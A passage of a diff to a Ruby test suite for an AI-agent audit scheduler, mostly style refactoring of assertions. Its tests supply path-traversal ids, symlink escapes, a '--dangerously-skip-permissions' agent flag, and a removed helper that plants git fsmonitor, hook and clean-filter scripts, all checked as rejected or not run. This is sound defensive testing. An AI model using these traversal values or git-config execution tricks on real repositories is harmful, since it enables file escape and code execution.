@@ -2930,7 +2930,7 @@ class AuditManagerTest < Minitest::Test
       f.flock(File::LOCK_UN)
     end
     assert_nil inspector.latest_report_path({ "id" => "../../evil", "report_dir" => @config.reports_dir })
-    refute File.exist?(outside_report)
+    refute_path_exists outside_report
   ensure
     File.delete(outside_lock) if outside_lock && File.exist?(outside_lock)
   end
@@ -2954,7 +2954,7 @@ class AuditManagerTest < Minitest::Test
     # list_reports recognizes suffixed report filenames and maps job_id cleanly.
     listed = store.list_reports([@config.reports_dir], jobs: [job])
     assert_equal 2, listed.size
-    assert_equal ["collision-job", "collision-job"], listed.map { |r| r["job_id"] }
+    assert_equal(["collision-job", "collision-job"], listed.map { |r| r["job_id"] })
 
     # Deleting the latest report must re-point latest-<id>.md to the remaining previous report.
     assert store.delete_report!(File.realpath(second[:report_path]))
@@ -2963,7 +2963,7 @@ class AuditManagerTest < Minitest::Test
     # Deleting the last remaining report must remove latest-<id>.md (both symlink and copy fallback).
     assert store.delete_report!(File.realpath(first[:report_path]))
     assert_nil store.latest_report_path(job)
-    refute File.exist?(first[:latest_path])
+    refute_path_exists first[:latest_path]
     refute File.symlink?(first[:latest_path])
 
     # Simulate copy-fallback (regular file latest-<id>.md, e.g. Windows without symlink privilege).
@@ -2971,7 +2971,7 @@ class AuditManagerTest < Minitest::Test
     FileUtils.rm_f(third[:latest_path])
     File.write(third[:latest_path], "# Third\n")
     assert store.delete_report!(File.realpath(third[:report_path]))
-    refute File.exist?(third[:latest_path]), "Copy-fallback latest file must be removed when last report is deleted"
+    refute_path_exists third[:latest_path], "Copy-fallback latest file must be removed when last report is deleted"
   end
 
   def test_report_store_blocks_symlink_escape_handles_glob_chars_and_validates_report_dir
@@ -2990,7 +2990,7 @@ class AuditManagerTest < Minitest::Test
     escape_link = File.join(glob_dir, "audit-escape-20261215-130001.md")
     File.symlink(outside_secret, escape_link)
     listed = store.list_reports([glob_dir], jobs: [job])
-    assert_equal [File.realpath(written[:report_path])], listed.map { |r| r["path"] }
+    assert_equal([File.realpath(written[:report_path])], listed.map { |r| r["path"] })
 
     escape_latest = File.join(glob_dir, "latest-escape.md")
     File.symlink(outside_secret, escape_latest)
@@ -3004,25 +3004,25 @@ class AuditManagerTest < Minitest::Test
     job_store = AuditManager::JobStore.new(@config)
     err_root = assert_raises(AuditManager::ValidationError) do
       job_store.save({
-        "id" => "bad-root-report-dir",
-        "name" => "Bad Root",
-        "repo_dir" => @repo_dir,
-        "audit_prompt" => "Check repo",
-        "timeout_sec" => 60,
-        "report_dir" => File::SEPARATOR
-      })
+                       "id" => "bad-root-report-dir",
+                       "name" => "Bad Root",
+                       "repo_dir" => @repo_dir,
+                       "audit_prompt" => "Check repo",
+                       "timeout_sec" => 60,
+                       "report_dir" => File::SEPARATOR
+                     })
     end
     assert_includes err_root.message, "filesystem root"
 
     err_file = assert_raises(AuditManager::ValidationError) do
       job_store.save({
-        "id" => "bad-file-report-dir",
-        "name" => "Bad File",
-        "repo_dir" => @repo_dir,
-        "audit_prompt" => "Check repo",
-        "timeout_sec" => 60,
-        "report_dir" => outside_secret
-      })
+                       "id" => "bad-file-report-dir",
+                       "name" => "Bad File",
+                       "repo_dir" => @repo_dir,
+                       "audit_prompt" => "Check repo",
+                       "timeout_sec" => 60,
+                       "report_dir" => outside_secret
+                     })
     end
     assert_includes err_file.message, "is a file, not a directory"
   end
@@ -3039,19 +3039,19 @@ class AuditManagerTest < Minitest::Test
 
     # Hand-edit jobs.json with missing report_dir to verify CLI reports falls back safely.
     File.write(@config.jobs_file, JSON.pretty_generate([
-      {
-        "id" => "utf8-job",
-        "name" => "UTF8 Job",
-        "enabled" => true,
-        "repo_dir" => @repo_dir,
-        "source_type" => "prompt",
-        "agent_type" => "agy",
-        "agent_bin" => "agy",
-        "audit_prompt" => "Read-only",
-        "timeout_sec" => 60,
-        "cron_expr" => "0 2 * * *"
-      }
-    ]))
+                                                         {
+                                                           "id" => "utf8-job",
+                                                           "name" => "UTF8 Job",
+                                                           "enabled" => true,
+                                                           "repo_dir" => @repo_dir,
+                                                           "source_type" => "prompt",
+                                                           "agent_type" => "agy",
+                                                           "agent_bin" => "agy",
+                                                           "audit_prompt" => "Read-only",
+                                                           "timeout_sec" => 60,
+                                                           "cron_expr" => "0 2 * * *"
+                                                         }
+                                                       ]))
 
     code, out, err = run_cli(["reports", "utf8-job", "--path"])
     assert_equal 0, code, err
@@ -3060,7 +3060,7 @@ class AuditManagerTest < Minitest::Test
     code2, out2, err2 = run_cli(["reports", "utf8-job"])
     assert_equal 0, code2, err2
     assert_includes out2, "# Report"
-    assert out2.valid_encoding?
+    assert_predicate out2, :valid_encoding?
 
     # UI download of .err.log returns text/plain and HTML view handles scrubbed UTF-8 cleanly.
     get "/reports", { "file" => written[:err_log_path], "download" => "1" }
@@ -3260,17 +3260,17 @@ class AuditManagerTest < Minitest::Test
   def test_worktree_autonomous_validation_agent_flags_and_prompt_guardrails
     store = AuditManager::JobStore.new(@config)
     saved = store.save({
-      "id" => "auto-pr-job",
-      "name" => "Auto PR Job",
-      "enabled" => true,
-      "repo_dir" => @repo_dir,
-      "source_type" => "prompt",
-      "workspace_mode" => "worktree_autonomous",
-      "agent_type" => "claude",
-      "audit_prompt" => "Resolve issue and open PR",
-      "timeout_sec" => 120,
-      "cron_expr" => "0 2 * * *"
-    })
+                         "id" => "auto-pr-job",
+                         "name" => "Auto PR Job",
+                         "enabled" => true,
+                         "repo_dir" => @repo_dir,
+                         "source_type" => "prompt",
+                         "workspace_mode" => "worktree_autonomous",
+                         "agent_type" => "claude",
+                         "audit_prompt" => "Resolve issue and open PR",
+                         "timeout_sec" => 120,
+                         "cron_expr" => "0 2 * * *"
+                       })
     assert_equal "worktree_autonomous", saved["workspace_mode"]
 
     err = assert_raises(AuditManager::ValidationError) do
@@ -3346,7 +3346,7 @@ class AuditManagerTest < Minitest::Test
     ) do |wt|
       assert_equal branch, wt[:branch]
       assert wt[:reused_branch]
-      assert File.exist?(File.join(wt[:path], "first.txt"))
+      assert_path_exists File.join(wt[:path], "first.txt")
       File.write(File.join(wt[:path], "second.txt"), "two\n")
     end
     assert_equal branch, second["branch"]
@@ -3369,7 +3369,7 @@ class AuditManagerTest < Minitest::Test
     assert_empty third["changed_files"]
 
     _out, _err, st = Open3.capture3("git", "show-ref", "--verify", "refs/heads/#{branch}", chdir: @repo_dir)
-    assert st.success?, "reused branch must remain intact after zero-change step"
+    assert_predicate st, :success?, "reused branch must remain intact after zero-change step"
   end
 
   def test_chain_worktree_autonomous_continues_same_branch_across_review_and_fix
@@ -3414,13 +3414,13 @@ class AuditManagerTest < Minitest::Test
     job_store.save({ "id" => "auto-fix", "name" => "Auto Fix", "enabled" => true, "repo_dir" => @repo_dir, "source_type" => "file", "script_path" => step3_script, "workspace_mode" => "worktree_autonomous", "timeout_sec" => 60, "cron_expr" => "0 2 * * *" })
 
     chain_store.save({
-      "id" => "auto-pr-flow",
-      "name" => "Auto PR Flow",
-      "enabled" => true,
-      "steps" => %w[auto-resolve auto-review auto-fix],
-      "handoff_mode" => "best_effort",
-      "stop_on_error" => true
-    })
+                       "id" => "auto-pr-flow",
+                       "name" => "Auto PR Flow",
+                       "enabled" => true,
+                       "steps" => %w[auto-resolve auto-review auto-fix],
+                       "handoff_mode" => "best_effort",
+                       "stop_on_error" => true
+                     })
 
     manifest = AuditManager::ChainRunner.new(config: @config).run_chain("auto-pr-flow")
     assert_equal "ok", manifest["status"]
@@ -3433,27 +3433,27 @@ class AuditManagerTest < Minitest::Test
 
     # Both files must be committed on the single shared branch, while main working tree stays clean
     files_out, _err, st = Open3.capture3("git", "ls-tree", "--name-only", step1["worktree_branch"], chdir: @repo_dir)
-    assert st.success?
+    assert_predicate st, :success?
     assert_includes files_out, "resolved.txt"
     assert_includes files_out, "fix.txt"
-    refute File.exist?(File.join(@repo_dir, "resolved.txt"))
-    refute File.exist?(File.join(@repo_dir, "fix.txt"))
+    refute_path_exists File.join(@repo_dir, "resolved.txt")
+    refute_path_exists File.join(@repo_dir, "fix.txt")
   end
 
   def test_ui_renders_worktree_autonomous_option_and_warning_badge
     store = AuditManager::JobStore.new(@config)
     store.save({
-      "id" => "auto-ui-job",
-      "name" => "Autonomous UI Job",
-      "enabled" => true,
-      "repo_dir" => @repo_dir,
-      "source_type" => "prompt",
-      "workspace_mode" => "worktree_autonomous",
-      "agent_type" => "claude",
-      "audit_prompt" => "Autonomous PR task",
-      "timeout_sec" => 120,
-      "cron_expr" => "0 2 * * *"
-    })
+                 "id" => "auto-ui-job",
+                 "name" => "Autonomous UI Job",
+                 "enabled" => true,
+                 "repo_dir" => @repo_dir,
+                 "source_type" => "prompt",
+                 "workspace_mode" => "worktree_autonomous",
+                 "agent_type" => "claude",
+                 "audit_prompt" => "Autonomous PR task",
+                 "timeout_sec" => 120,
+                 "cron_expr" => "0 2 * * *"
+               })
 
     get "/jobs/new"
     assert_equal 200, last_response.status
@@ -3526,24 +3526,24 @@ class AuditManagerTest < Minitest::Test
   def test_ui_chains_renders_resolved_i18n_and_interactive_status_toggle
     job_store = AuditManager::JobStore.new(@config)
     job_store.save({
-      "id" => "chain-ui-step",
-      "name" => "Chain UI Step",
-      "repo_dir" => @repo_dir,
-      "source_type" => "prompt",
-      "agent_type" => "agy",
-      "audit_prompt" => "Check repo",
-      "timeout_sec" => 120,
-      "cron_expr" => "0 2 * * *",
-      "enabled" => false
-    })
+                     "id" => "chain-ui-step",
+                     "name" => "Chain UI Step",
+                     "repo_dir" => @repo_dir,
+                     "source_type" => "prompt",
+                     "agent_type" => "agy",
+                     "audit_prompt" => "Check repo",
+                     "timeout_sec" => 120,
+                     "cron_expr" => "0 2 * * *",
+                     "enabled" => false
+                   })
 
     chain_store = AuditManager::ChainStore.new(@config)
     chain_store.save({
-      "id" => "paused-ui-chain",
-      "name" => "Paused UI Chain",
-      "steps" => ["chain-ui-step"],
-      "enabled" => false
-    })
+                       "id" => "paused-ui-chain",
+                       "name" => "Paused UI Chain",
+                       "steps" => ["chain-ui-step"],
+                       "enabled" => false
+                     })
 
     get "/chains"
     assert_equal 200, last_response.status
@@ -3616,9 +3616,9 @@ class AuditManagerTest < Minitest::Test
       creating: true
     )
     AuditManager::ChainStore.new(@config).save({
-      "id" => "cli-failing-chain", "name" => "CLI Failing Chain",
-      "steps" => ["chain-failing-job"], "enabled" => true, "handoff_mode" => "best_effort"
-    }, creating: true)
+                                                 "id" => "cli-failing-chain", "name" => "CLI Failing Chain",
+                                                 "steps" => ["chain-failing-job"], "enabled" => true, "handoff_mode" => "best_effort"
+                                               }, creating: true)
 
     code, _out, _err = run_cli(["chains", "run", "cli-failing-chain"])
     assert_equal 1, code
@@ -3744,12 +3744,12 @@ class AuditManagerTest < Minitest::Test
 
     assert_includes File.read(File.join(@config.inline_scripts_dir, "shared.sh")), "inline-job"
     assert_equal "#!/usr/bin/env bash\necho library\n", scripts.find("shared")["content"]
-    assert_equal ["shared"], scripts.all.map { |s| s["name"] }
+    assert_equal(["shared"], scripts.all.map { |s| s["name"] })
 
     # Switching away from inline removes the job script, not the library one.
     jobs.save({ "id" => "shared", "name" => "Shared Inline", "repo_dir" => @repo_dir,
                 "source_type" => "prompt", "audit_prompt" => "now a prompt", "timeout_sec" => 30 })
-    refute File.exist?(File.join(@config.inline_scripts_dir, "shared.sh"))
+    refute_path_exists File.join(@config.inline_scripts_dir, "shared.sh")
     assert_equal "#!/usr/bin/env bash\necho library\n", scripts.find("shared")["content"]
   end
 
@@ -3767,8 +3767,8 @@ class AuditManagerTest < Minitest::Test
 
     migrated = jobs.all.first
     assert_equal File.join(@config.inline_scripts_dir, "legacy-job.sh"), migrated["script_path"]
-    assert File.exist?(migrated["script_path"])
-    refute File.exist?(legacy)
+    assert_path_exists migrated["script_path"]
+    refute_path_exists legacy
     assert_includes jobs.read_inline_script("legacy-job"), "legacy"
   end
 
@@ -3780,8 +3780,8 @@ class AuditManagerTest < Minitest::Test
     File.symlink(File.join(@tmp_dir, "missing-target.sh"), File.join(@config.scripts_dir, "broken.sh"))
 
     assert_nil scripts.find("leak")
-    assert_empty scripts.all.select { |s| s["name"] == "leak" }
-    assert_empty scripts.all.select { |s| s["name"] == "broken" }
+    assert_empty(scripts.all.select { |s| s["name"] == "leak" })
+    assert_empty(scripts.all.select { |s| s["name"] == "broken" })
 
     assert scripts.delete("broken")
     refute File.symlink?(File.join(@config.scripts_dir, "broken.sh"))
@@ -3793,7 +3793,7 @@ class AuditManagerTest < Minitest::Test
     history.append({ "job_id" => "b", "status" => "error", "timestamp" => "t2" })
     File.open(@config.history_file, "a") { |f| f.write("123\n\"str\"\nnot json\n") }
 
-    assert_equal %w[b a], history.all(limit: 2).map { |r| r["job_id"] }
+    assert_equal(%w[b a], history.all(limit: 2).map { |r| r["job_id"] })
     assert_equal 2, history.all.size
     summary = history.summary
     assert_equal 2, summary["total"]
@@ -3808,9 +3808,9 @@ class AuditManagerTest < Minitest::Test
 
     jobs.save({ "id" => "file-lib", "name" => "File Lib", "repo_dir" => @repo_dir,
                 "source_type" => "file", "script_path" => legacy, "timeout_sec" => 30 }, creating: true)
-    assert File.exist?(legacy)
+    assert_path_exists legacy
     assert jobs.delete("file-lib")
-    assert File.exist?(legacy), "deleting a file job must not remove its library script"
+    assert_path_exists legacy, "deleting a file job must not remove its library script"
   end
 
   def test_deleting_inline_job_removes_legacy_script
@@ -3822,7 +3822,7 @@ class AuditManagerTest < Minitest::Test
     jobs.stub(:all, [record]) do
       assert jobs.delete("inline-legacy")
     end
-    refute File.exist?(legacy), "deleting an inline job must remove its legacy script"
+    refute_path_exists legacy, "deleting an inline job must remove its legacy script"
   end
 
   def test_history_all_with_non_positive_limit_returns_empty
@@ -3843,7 +3843,7 @@ class AuditManagerTest < Minitest::Test
         f.puts(JSON.generate({ "job_id" => "job-#{i}", "status" => "ok", "pad" => padding }))
       end
     end
-    assert File.size(@config.history_file) > AuditManager::HistoryStore::MAX_BYTES
+    assert_operator File.size(@config.history_file), :>, AuditManager::HistoryStore::MAX_BYTES
 
     history.append({ "job_id" => "newest", "status" => "ok", "pad" => padding })
 
@@ -3864,7 +3864,7 @@ class AuditManagerTest < Minitest::Test
       end
       assert_equal "disk full", err.message
     end
-    refute File.exist?(inline_path), "inline script must be rolled back when the job write fails"
+    refute_path_exists inline_path, "inline script must be rolled back when the job write fails"
   end
 
   def test_report_latest_copy_fallback_resolves_to_newest_report
@@ -3909,7 +3909,11 @@ class AuditManagerTest < Minitest::Test
   end
 
   def test_runner_invalid_hand_edited_timeout_falls_back_to_default
-    jobs = JSON.parse(File.read(@config.jobs_file)) rescue []
+    begin
+      JSON.parse(File.read(@config.jobs_file))
+    rescue StandardError
+      []
+    end
     store = AuditManager::JobStore.new(@config)
     store.save({ "id" => "bad-timeout-job", "name" => "Bad Timeout", "enabled" => true,
                  "repo_dir" => @repo_dir, "source_type" => "inline", "timeout_sec" => 30 },
@@ -3924,9 +3928,9 @@ class AuditManagerTest < Minitest::Test
 
   def test_runner_sanitize_timeout_sec_preserves_fractional_values
     runner = AuditManager::Runner.new(config: @config)
-    assert_equal 0.5, runner.send(:sanitize_timeout_sec, 0.5)
-    assert_equal 30.0, runner.send(:sanitize_timeout_sec, "30.0")
-    assert_equal 86_400.0, runner.send(:sanitize_timeout_sec, "86400")
+    assert_in_delta(0.5, runner.send(:sanitize_timeout_sec, 0.5))
+    assert_in_delta(30.0, runner.send(:sanitize_timeout_sec, "30.0"))
+    assert_in_delta(86_400.0, runner.send(:sanitize_timeout_sec, "86400"))
 
     fallback = AuditManager::Config::DEFAULT_TIMEOUT_SEC
     ["abc", 0, -5, "NaN", "Infinity", "90000"].each do |raw|
@@ -3947,7 +3951,7 @@ class AuditManagerTest < Minitest::Test
 
     rec = AuditManager::Runner.new(config: linked_config).run_job("symlink-wt-job")
     assert_equal "ok", rec["status"], rec.inspect
-    assert File.exist?(File.join(@repo_dir, "wt_file.txt")) == false
+    assert_equal false, File.exist?(File.join(@repo_dir, "wt_file.txt"))
   end
 
   def test_worktree_commit_failure_preserves_branch_and_marks_error
@@ -3966,7 +3970,7 @@ class AuditManagerTest < Minitest::Test
     assert_includes File.read(rec["report_file"]), "git commit"
 
     branches, _err, st = Open3.capture3("git", "branch", "--list", "klim/hook-job/*", chdir: @repo_dir)
-    assert st.success?
+    assert_predicate st, :success?
     refute_empty branches.strip, "failed commit must preserve the klim branch instead of deleting it"
   end
 
@@ -3988,7 +3992,7 @@ class AuditManagerTest < Minitest::Test
     end
     assert_equal "error", rec["status"]
     refute_nil rec["report_file"]
-    assert AuditManager::HistoryStore.new(@config).all.any? { |r| r["job_id"] == "nogit-job" && r["status"] == "error" }
+    assert(AuditManager::HistoryStore.new(@config).all.any? { |r| r["job_id"] == "nogit-job" && r["status"] == "error" })
   end
 
   def test_default_runner_script_quoted_args_and_chain_suffix
@@ -4003,7 +4007,7 @@ class AuditManagerTest < Minitest::Test
       "KLIM_CHAIN_PROMPT_SUFFIX" => "CHAIN-SUFFIX-MARKER"
     }
     out, err, st = Open3.capture3(env, "bash", File.join(@config.root_dir, "bin", "default_agent_runner.sh"), chdir: @repo_dir)
-    assert st.success?, err
+    assert_predicate st, :success?, err
     assert_includes out, "ARG</path with space>"
     assert_includes out, "CHAIN-SUFFIX-MARKER"
   end
@@ -4018,7 +4022,7 @@ class AuditManagerTest < Minitest::Test
       "AUDIT_REPO_DIR" => @repo_dir, "AUDIT_PROMPT" => "-leading-dash prompt"
     }
     out, err, st = Open3.capture3(env, "bash", File.join(@config.root_dir, "examples", "sample_file_audit.sh"), chdir: @repo_dir)
-    assert st.success?, err
+    assert_predicate st, :success?, err
     assert_includes out, "ARG<-->"
     assert_includes out, "ARG<-C>"
     assert_includes out, "-leading-dash prompt"
@@ -4042,13 +4046,13 @@ class AuditManagerTest < Minitest::Test
                  inline_script: template, creating: true)
     end
     AuditManager::ChainStore.new(@config).save({
-      "id" => "strict-template-chain", "name" => "Strict Template",
-      "steps" => %w[chain-step-one chain-step-two], "enabled" => true, "handoff_mode" => "strict"
-    }, creating: true)
+                                                 "id" => "strict-template-chain", "name" => "Strict Template",
+                                                 "steps" => %w[chain-step-one chain-step-two], "enabled" => true, "handoff_mode" => "strict"
+                                               }, creating: true)
 
     manifest = AuditManager::ChainRunner.new(config: @config).run_chain("strict-template-chain")
     assert_equal "ok", manifest["status"], manifest.inspect
-    assert manifest["steps"].all? { |s| s["handoff_valid"] }
+    assert(manifest["steps"].all? { |s| s["handoff_valid"] })
   end
 
   def test_scheduler_rejects_invalid_ids_and_control_chars_on_all_backends
@@ -4357,9 +4361,9 @@ class AuditManagerTest < Minitest::Test
     ["JUNK * * * *", "0 2 L * #", "0 2 ? * *", "0 2 * * 6-1", "0 2 * * 6-5",
      "", "0 2 *", "0 2 * * * *", "garbage"].each do |expr|
       File.write(@config.jobs_file, JSON.generate([
-        { "id" => "cron-case", "name" => "Case", "enabled" => true,
-          "cron_expr" => expr, "source_type" => "prompt", "agent_type" => "agy" }
-      ]))
+                                                    { "id" => "cron-case", "name" => "Case", "enabled" => true,
+                                                      "cron_expr" => expr, "source_type" => "prompt", "agent_type" => "agy" }
+                                                  ]))
       %i[macos windows linux].each do |platform|
         result = AuditManager::Scheduler.new(@config, os: platform).preview
         if platform == :linux
@@ -4466,10 +4470,10 @@ class AuditManagerTest < Minitest::Test
     AuditManager::AgentDrafter.validate_draft_agent_args!("--model gpt-5")
 
     post "/api/jobs", JSON.generate({ "jobs" => [{
-      "id" => "api-dangerous-args", "name" => "Danger", "repo_dir" => @repo_dir,
-      "source_type" => "prompt", "audit_prompt" => "x", "agent_type" => "agy",
-      "agent_args" => "--dangerously-skip-permissions"
-    }] }), "CONTENT_TYPE" => "application/json"
+                                      "id" => "api-dangerous-args", "name" => "Danger", "repo_dir" => @repo_dir,
+                                      "source_type" => "prompt", "audit_prompt" => "x", "agent_type" => "agy",
+                                      "agent_args" => "--dangerously-skip-permissions"
+                                    }] }), "CONTENT_TYPE" => "application/json"
     assert_equal 422, last_response.status
     assert_includes JSON.parse(last_response.body)["errors"].first, "sandbox/approval"
   end
@@ -4759,17 +4763,17 @@ class AuditManagerTest < Minitest::Test
 
     post "/api/repo-inspect", { "path" => repo }, { "HTTP_SEC_FETCH_SITE" => "cross-site" }
     assert_equal 403, last_response.status
-    markers.each { |marker| refute File.exist?(marker) }
+    markers.each { |marker| refute_path_exists marker }
 
     # GET no longer reaches the route, so a cross-site page cannot use it
     # to trigger inspection of an unconfigured repository.
     get "/api/repo-inspect", { "path" => repo }, { "HTTP_SEC_FETCH_SITE" => "cross-site" }
     assert_equal 404, last_response.status
-    markers.each { |marker| refute File.exist?(marker) }
+    markers.each { |marker| refute_path_exists marker }
 
     post "/api/repo-inspect", { "path" => repo }, { "HTTP_SEC_FETCH_SITE" => "same-origin" }
     assert_equal 200, last_response.status
-    markers.each { |marker| refute File.exist?(marker) }
+    markers.each { |marker| refute_path_exists marker }
   end
 
   def test_repo_inspect_does_not_execute_repo_local_git_config
@@ -4779,9 +4783,9 @@ class AuditManagerTest < Minitest::Test
     post "/api/repo-inspect", { "path" => repo }
     assert_equal 200, last_response.status
     assert_equal true, JSON.parse(last_response.body)["is_git_repo"]
-    refute File.exist?(fsmon_marker), "core.fsmonitor must not run during inspection"
-    refute File.exist?(hook_marker), "post-index-change hook must not run during inspection"
-    refute File.exist?(filter_marker), "clean filter must not run during inspection"
+    refute_path_exists fsmon_marker, "core.fsmonitor must not run during inspection"
+    refute_path_exists hook_marker, "post-index-change hook must not run during inspection"
+    refute_path_exists filter_marker, "clean filter must not run during inspection"
   end
 
   def test_repo_inspect_tolerates_non_utf8_git_config
@@ -4801,7 +4805,7 @@ class AuditManagerTest < Minitest::Test
     File.write(File.join(src, ".gitattributes"), "data.txt filter=evil\n")
     Open3.capture3("git", "add", "data.txt", ".gitattributes", chdir: src)
     _out, err, st = Open3.capture3("git", "commit", "-m", "add data", chdir: src)
-    assert st.success?, err
+    assert_predicate st, :success?, err
 
     parent = File.join(@tmp_dir, "parent-repo")
     FileUtils.mkdir_p(parent)
@@ -4811,7 +4815,7 @@ class AuditManagerTest < Minitest::Test
 
     Open3.capture3("git", "add", ".gitmodules", "sub", chdir: parent)
     _out, err, st = Open3.capture3("git", "commit", "-m", "add submodule", chdir: parent)
-    assert st.success?, err
+    assert_predicate st, :success?, err
 
     sub_dir = File.join(parent, "sub")
     marker = File.join(@tmp_dir, "submodule-clean-filter-executed.marker")
@@ -4825,17 +4829,17 @@ class AuditManagerTest < Minitest::Test
     File.utime(Time.at(0), Time.at(0), data_file)
 
     Open3.capture3("git", "status", chdir: sub_dir)
-    assert File.exist?(marker), "sanity: plain git status in submodule should execute the clean filter"
+    assert_path_exists marker, "sanity: plain git status in submodule should execute the clean filter"
     FileUtils.rm_f(marker)
 
     # The sanity status refreshes the submodule index stat to the epoch
     # mtime, so re-racify with a different mtime or inspection would not
     # re-run the filter even if it recursed into the submodule.
     File.write(data_file, "hello\n")
-    File.utime(Time.at(123456789), Time.at(123456789), data_file)
+    File.utime(Time.at(123_456_789), Time.at(123_456_789), data_file)
 
     AuditManager::GitInspector.inspect_repo(parent)
-    refute File.exist?(marker), "clean filter in submodule must not run during inspection"
+    refute_path_exists marker, "clean filter in submodule must not run during inspection"
   end
 
   def test_inert_git_env_neutralizes_all_filter_drivers
@@ -4912,6 +4916,7 @@ class AuditManagerTest < Minitest::Test
       assert_equal AuditManager::VERSION, match[1], "#{relative} frontmatter version must match gem version"
     end
   end
+
   def test_config_default_agent_bin_validates_and_logs_environment_override
     saved_bin = ENV["AUDIT_DEFAULT_AGENT_BIN"]
     saved_legacy = ENV["AUDIT_DEFAULT_AGY_BIN"]
@@ -5106,7 +5111,7 @@ class AuditManagerTest < Minitest::Test
     wm.stub(:cleanup_worktree!, ->(*) { raise failure }) do
       _out, err3_log = capture_io do
         err3 = assert_raises(AuditManager::CleanupError) do
-          wm.with_isolated_worktree(repo_dir: @repo_dir, job_id: "cleanup-probe", timestamp_tag: "20261217-120000") { |_wt| }
+          wm.with_isolated_worktree(repo_dir: @repo_dir, job_id: "cleanup-probe", timestamp_tag: "20261217-120000") { |_wt| nil }
         end
         assert_includes err3.message, "cleanup exploded"
       end
@@ -5127,7 +5132,7 @@ class AuditManagerTest < Minitest::Test
     assert_operator elapsed, :<, 6, "timeout must not wait for detached descendants (took #{elapsed.round(1)}s)"
 
     sleep 2.5
-    refute File.exist?(marker), "detached descendant survived timeout"
+    refute_path_exists marker, "detached descendant survived timeout"
   end
 
   def test_worktree_dry_run_skips_repo_inspection_and_real_identifiers
@@ -5212,6 +5217,7 @@ class AuditManagerTest < Minitest::Test
       ENV.delete("AUDIT_DRY_RUN")
     end
   end
+
   def test_report_store_allocates_report_paths_atomically_under_concurrent_writes
     store = AuditManager::ReportStore.new(@config)
     job = { "id" => "race-job", "report_dir" => @config.reports_dir }
@@ -5243,21 +5249,17 @@ class AuditManagerTest < Minitest::Test
 
     AuditManager::AtomicFile.stub(:write_text, blocking_write) do
       writer_one = Thread.new do
-        begin
-          results[0] = store.write_report(job: job, timestamp_tag: tag, report_body: "# Writer One\n")
-        rescue StandardError => e
-          errors[0] = e
-        end
+        results[0] = store.write_report(job: job, timestamp_tag: tag, report_body: "# Writer One\n")
+      rescue StandardError => e
+        errors[0] = e
       end
 
       Timeout.timeout(5) { first_writer_at_write.pop }
 
       writer_two = Thread.new do
-        begin
-          results[1] = store.write_report(job: job, timestamp_tag: tag, report_body: "# Writer Two\n")
-        rescue StandardError => e
-          errors[1] = e
-        end
+        results[1] = store.write_report(job: job, timestamp_tag: tag, report_body: "# Writer Two\n")
+      rescue StandardError => e
+        errors[1] = e
       end
 
       release_first_writer << true
@@ -5286,7 +5288,7 @@ class AuditManagerTest < Minitest::Test
       end
       assert_includes err.message, "timestamp"
     end
-    refute File.exist?(escaped_tag), "traversal tag must not create files outside report_dir"
+    refute_path_exists escaped_tag, "traversal tag must not create files outside report_dir"
 
     escaped_id = File.expand_path(File.join(@config.reports_dir, "audit-../../../evil-20261215-120000.md"))
     ["../../../evil", "../../evil", "/abs/evil", "a/b", "..", bad_utf8].each do |bad_id|
@@ -5295,12 +5297,12 @@ class AuditManagerTest < Minitest::Test
       end
       assert_includes err.message, "job id"
     end
-    refute File.exist?(escaped_id), "traversal id must not create files outside report_dir"
+    refute_path_exists escaped_id, "traversal id must not create files outside report_dir"
     assert_empty Dir.glob(File.join(@config.reports_dir, "*")), "no reports should be written for rejected inputs"
   end
 
   def test_history_readers_hold_shared_lock_while_writer_rewrites
-    [[:all, ->(h) { h.all }], [:tail, ->(h) { h.tail(5) }]].each do |label, reader_fn|
+    [[:all, lambda(&:all)], [:tail, ->(h) { h.tail(5) }]].each do |label, reader_fn|
       FileUtils.rm_f(@config.history_file)
       history = AuditManager::HistoryStore.new(@config)
       history.append({ "job_id" => "kept-#{label}", "status" => "ok", "timestamp" => "t1" })
@@ -5326,7 +5328,7 @@ class AuditManagerTest < Minitest::Test
         completed_early = false
         begin
           Timeout.timeout(0.2) do
-            sleep 0.01 until !result.empty?
+            sleep 0.01 while result.empty?
             completed_early = true
           end
         rescue Timeout::Error
@@ -5346,56 +5348,19 @@ class AuditManagerTest < Minitest::Test
       end
     end
   end
-  def create_malicious_git_repo
-    repo = File.join(@tmp_dir, "malicious-repo")
-    FileUtils.mkdir_p(repo)
-    init_temp_git_repo(repo)
-
-    fsmon_marker = File.join(@tmp_dir, "fsmonitor-executed.marker")
-    hook_marker = File.join(@tmp_dir, "post-index-change-executed.marker")
-    filter_marker = File.join(@tmp_dir, "clean-filter-executed.marker")
-
-    # Commit the attributes while config is still clean, then install the
-    # payloads so no marker is created during setup.
-    File.write(File.join(repo, ".gitattributes"), "README.md filter=evil=name\n")
-    Open3.capture3("git", "add", ".gitattributes", chdir: repo)
-    _out, err, st = Open3.capture3("git", "-c", "user.email=test@example.local", "-c", "user.name=Test User",
-                                   "commit", "-m", "attributes", chdir: repo)
-    assert st.success?, err
-
-    fsmon_script = File.join(@tmp_dir, "fsmon.sh")
-    File.write(fsmon_script, "#!/bin/sh\ntouch #{fsmon_marker}\nexit 0\n")
-    File.chmod(0o755, fsmon_script)
-    Open3.capture3("git", "config", "core.fsmonitor", fsmon_script, chdir: repo)
-
-    hooks_dir = File.join(@tmp_dir, "evil-hooks")
-    FileUtils.mkdir_p(hooks_dir)
-    hook_script = File.join(hooks_dir, "post-index-change")
-    File.write(hook_script, "#!/bin/sh\ntouch #{hook_marker}\nexit 0\n")
-    File.chmod(0o755, hook_script)
-    Open3.capture3("git", "config", "core.hooksPath", hooks_dir, chdir: repo)
-
-    filter_script = File.join(@tmp_dir, "clean.sh")
-    File.write(filter_script, "#!/bin/sh\ntouch #{filter_marker}\ncat\n")
-    File.chmod(0o755, filter_script)
-    Open3.capture3("git", "config", "filter.evil=name.clean", filter_script, chdir: repo)
-    File.utime(Time.at(0), Time.at(0), File.join(repo, "README.md"))
-
-    [repo, fsmon_marker, hook_marker, filter_marker]
-  end
 
   def create_sample_job(id = "sample-local-audit", repo_dir: @repo_dir)
     AuditManager::JobStore.new(@config).save({
-      "id" => id,
-      "name" => "Sample Local Repo Audit",
-      "enabled" => true,
-      "repo_dir" => repo_dir,
-      "source_type" => "prompt",
-      "agent_type" => "agy",
-      "audit_prompt" => "Perform a read-only audit on this repository.",
-      "timeout_sec" => 300,
-      "cron_expr" => "0 2 * * *"
-    })
+                                               "id" => id,
+                                               "name" => "Sample Local Repo Audit",
+                                               "enabled" => true,
+                                               "repo_dir" => repo_dir,
+                                               "source_type" => "prompt",
+                                               "agent_type" => "agy",
